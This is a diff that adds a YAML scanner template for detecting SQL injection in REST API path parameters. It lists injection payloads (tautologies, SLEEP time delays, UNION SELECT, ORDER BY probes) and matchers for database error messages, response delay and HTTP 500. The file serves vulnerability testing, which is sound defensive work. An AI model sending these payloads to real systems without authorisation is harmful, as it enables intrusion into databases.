@@ -1,0 +1,41 @@
+id: sqli-rest-path-param
+
+info:
+  name: 'SQL Injection via REST API Path Parameters'
+  severity: 'high'
+  description: |
+    /api/users/1, /api/products/123 형태의 REST API 경로 파라미터 SQLi 탐지.
+    URL 경로에 직접 포함된 값이 DB 조회에 사용될 때 발생.
+
+definition:
+  method: ['GET', 'DELETE']
+  position: ['query']
+
+payloads:
+  - "1'"
+  - "1%27"
+  - "1 OR 1=1--"
+  - "1' AND '1'='1"
+  - "1' AND SLEEP(5)--"
+  - "1 AND SLEEP(5)"
+  - "1' UNION SELECT NULL--"
+  - "1' ORDER BY 999--"
+
+matchers-condition: or
+
+matchers:
+  - type: word
+    words:
+      - 'you have an error in your sql syntax'
+      - 'warning: mysql'
+      - 'ora-'
+      - 'unclosed quotation mark'
+      - 'syntax error'
+      - 'sql error'
+
+  - type: time
+    delay: 5
+
+  - type: status
+    status:
+      - 500
